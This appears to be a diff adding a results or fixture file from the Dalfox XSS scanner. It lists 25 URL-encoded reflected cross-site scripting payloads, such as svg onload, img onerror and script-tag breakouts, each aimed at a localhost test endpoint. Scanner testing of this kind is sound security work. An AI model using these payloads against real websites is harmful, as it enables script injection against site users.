@@ -1,0 +1,29 @@
+: 
+original: 25
+: 25
+==================================================
+ #1: http://localhost:8888/xss/reflect?in=&q=test%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
+ #2: http://localhost:8888/xss/reflect?in=&q=test%22%3E%3CiFrAme%2Fsrc%3DjaVascRipt%3Aalert%281%29+class%3Ddalfox%3E%3C%2FiFramE%3E
+ #3: http://localhost:8888/xss/reflect?input=&q=test%27%3E%3Ca+href%3D%27javascript%26colon%3Balert%281%29%27%3Eclick
+ #4: http://localhost:8888/xss/reflect?input=&q=test%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22+class%3Ddalfox%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez
+ #5: http://localhost:8888/xss/reflect?input=&q=test%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez
+ #6: http://localhost:8888/xss/reflect?input=&q=test%27%3E%3Csvg%2Fclass%3D%27dalfox%27onLoad%3Dalert%281%29%3E
+ #7: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez
+ #8: http://localhost:8888/xss/reflect?param=&q=test%27%22%3E%3Csvg%2Fonload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #9: http://localhost:8888/xss/reflect?param=&q=test%3C%2FScriPt%3E%3CsCripT+id%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E
+ #10: http://localhost:8888/xss/reflect?q=test%22%3Easd&test=
+ #11: http://localhost:8888/xss/reflect?q=test%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E&test=
+ #12: http://localhost:8888/xss/reflect?q=test%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22+class%3Ddalfox%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez&search=
+ #13: http://localhost:8888/xss/reflect?q=test%3C%2FScriPt%3E%3CsCripT+id%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E&search=
+ #14: http://localhost:8888/xss/reflect?in=&q=test%22%3E%3CSvg%2Fonload%3Dalert%281%29+class%3Ddlafox%3E
+ #15: http://localhost:8888/xss/reflect?in=&q=test%3Cxmp%3E%3Cp+title%3D%22%3C%2Fxmp%3E%3Csvg%2Fonload%3Dalert%281%29%3E
+ #16: http://localhost:8888/xss/reflect?in=&q=test%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E
+ #17: http://localhost:8888/xss/reflect?input=&q=test%22%3E%3Csvg%2FOnLoad%3D%22%60%24%7Bprompt%60%60%7D%60%22%3E
+ #18: http://localhost:8888/xss/reflect?input=&q=test%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #19: http://localhost:8888/xss/reflect?param=&q=test%27%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
+ #20: http://localhost:8888/xss/reflect?param=&q=test%3C%2FScriPt%3E%3CsCripT+id%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E
+ #21: http://localhost:8888/xss/reflect?q=test%27%3Easd&test=
+ #22: http://localhost:8888/xss/reflect?q=test%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez&test=
+ #23: http://localhost:8888/xss/reflect?q=test%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E&test=
+ #24: http://localhost:8888/xss/reflect?q=test%22%3E%3CSvg%2Fonload%3Dalert%281%29+class%3Ddlafox%3E&search=
+ #25: http://localhost:8888/xss/reflect?q=test%3C%2FScriPt%3E%3CsCripT+id%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E&search=
